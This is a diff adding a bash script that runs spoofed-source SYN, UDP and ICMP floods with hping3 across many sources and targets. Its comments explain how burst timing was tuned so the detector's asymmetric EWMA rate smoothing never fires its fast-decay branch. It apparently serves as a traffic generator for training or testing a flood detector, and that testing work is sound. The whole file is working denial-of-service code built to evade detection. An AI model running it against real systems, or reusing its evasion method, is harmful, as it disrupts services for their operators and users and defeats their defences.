@@ -1,0 +1,76 @@
+#!/bin/bash
+# Multi-source, multi-protocol flood, jittered, continuous.
+#
+# Replaces attack_mp's continuous, unpaced `hping3 --flood` per source with
+# short randomised bursts of varying intensity. Earlier version also let a
+# source sit fully silent for 5-20s (1 in 6 chance per cycle) to vary the
+# active source count -- confirmed by reading stage1/src/analysis.rs to be
+# exactly the wrong move: the sensor's EWMA rate update is asymmetric,
+# climbing slowly (alpha=0.125) but collapsing almost instantly (alpha=0.8)
+# the moment the raw rate crashes below 10% of its current value. A full
+# silence, even briefly, re-triggers that fast-decay branch and flattens
+# the smoothed rate the classifier actually measures, regardless of how
+# sharp the raw packets were. This version varies burst intensity
+# continuously instead and never goes fully silent, so the raw rate stays
+# within a band the fast-decay branch does not fire on.
+# See docs/training.md#generator-timing-regularity.
+#
+# Usage: ./attack_mp_jittered [targets_file] [source_ips_file] [duration_seconds]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-150}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t SOURCES < "$SOURCES_FILE"
+PROTOCOLS=("syn" "udp" "icmp")
+
+PIDS=()
+
+jittered_worker() {
+    local src="$1" dst_ip="$2" dst_port="$3" proto="$4"
+    local end=$(( $(date +%s) + DURATION ))
+    while [ "$(date +%s)" -lt "$end" ]; do
+        # Vary intensity every cycle, but always send something: a full
+        # stop is what collapses the smoothed rate, not a lighter burst.
+        local count=$((RANDOM % 350 + 60))
+        local interval_us=$((RANDOM % 2500 + 300))
+
+        case "$proto" in
+            syn)
+                hping3 -S -p "$dst_port" -a "$src" -c "$count" -i "u${interval_us}" "$dst_ip" \
+                    >> "/tmp/jflood_${src}_syn.log" 2>&1 || true
+                ;;
+            udp)
+                hping3 --udp -p "$dst_port" -a "$src" -c "$count" -i "u${interval_us}" "$dst_ip" \
+                    >> "/tmp/jflood_${src}_udp.log" 2>&1 || true
+                ;;
+            icmp)
+                hping3 --icmp -a "$src" -c "$count" -i "u${interval_us}" "$dst_ip" \
+                    >> "/tmp/jflood_${src}_icmp.log" 2>&1 || true
+                ;;
+        esac
+
+        # Short gap between bursts, never long enough on its own to read as
+        # silence once summed across every other concurrently active source.
+        sleep "$(awk -v min=0.05 -v max=0.6 'BEGIN{srand('"$RANDOM"'); print min+rand()*(max-min)}')"
+    done
+}
+
+i=0
+for src in "${SOURCES[@]}"; do
+    target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+    dst_ip="${target%%:*}"
+    dst_port="${target##*:}"
+    proto="${PROTOCOLS[$((i % ${#PROTOCOLS[@]}))]}"
+
+    jittered_worker "$src" "$dst_ip" "$dst_port" "$proto" &
+    PIDS+=($!)
+    i=$((i + 1))
+done
+
+echo "Started ${#PIDS[@]} jittered flood workers across ${#TARGETS[@]} target(s) and ${#PROTOCOLS[@]} protocols."
+echo "Running for ${DURATION}s..."
+wait "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
